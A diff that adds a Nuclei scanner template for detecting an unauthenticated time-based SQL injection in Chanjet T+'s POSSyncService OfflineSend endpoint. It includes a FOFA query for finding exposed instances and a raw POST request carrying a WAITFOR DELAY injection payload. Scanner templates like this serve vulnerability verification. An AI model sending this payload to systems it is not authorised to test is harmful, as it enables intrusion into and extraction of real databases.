@@ -1,0 +1,50 @@
+id: changjet-tplus-possyncservice-offlinesend-sqli
+
+info:
+  name: 畅捷通T+ POSSyncService OfflineSend SQL 注入漏洞
+  author: Tjpan
+  severity: high
+  description: |
+    畅捷通T+ 协同管理平台的 /tplus/POSSyncService.asmx/OfflineSend 接口在处理
+    POS 离线单据同步（OfflineSend）时，对 dstOrderCode 等参数拼接 SQL，攻击者可
+    注入 MSSQL WAITFOR DELAY 语句造成时间盲注，无需认证即可执行。利用该漏洞可
+    通过延时差异判断任意 SQL 语句的执行结果，进一步拖库或提权。本模板以 5 秒延时
+    为验证载荷，响应耗时落在 5~12 秒区间即判定存在注入——设置上界是为了排除
+    "服务器本身响应就慢"造成的误报，同时要求状态码 200 以排除 500 报错页也慢的情况。
+  classification:
+    cwe-id:
+      - 89
+  tags: changjet, tplus, sqli, time-based, mssql, waitfor, offlinesend
+  metadata:
+    fofa-query: app="畅捷通-TPlus"
+    product: 畅捷通T+
+    vendor: Changejet
+    version: "T+2026: 补丁号<2026.000.000.00157 / T+13.0: 补丁号<13.000.001.0573"
+
+http:
+  - raw:
+      - |
+        @timeout: 30s
+        POST /tplus/POSSyncService.asmx/OfflineSend HTTP/1.1
+        Host: {{Hostname}}
+        Accept-Encoding: gzip
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+        User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 14_3_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.1 Safari/605.1.15
+
+        accNum=1&ladingCode=1&idstore=1&posCode=1&dstOrderCode=1';WAITFOR DELAY '0:0:5'--
+
+    matchers-condition: and
+    matchers:
+      # 状态码 200 排除 500 报错页也慢导致的误报
+      - type: status
+        status:
+          - 200
+      # 下界 5s：对应注入的 WAITFOR DELAY '0:0:5'
+      - type: dsl
+        dsl:
+          - "duration >= 5"
+      # 上界 12s：排除服务器本身慢导致的误报（不能写成 5 <= duration <= 12，nuclei DSL 不支持链式比较）
+      - type: dsl
+        dsl:
+          - "duration <= 12"
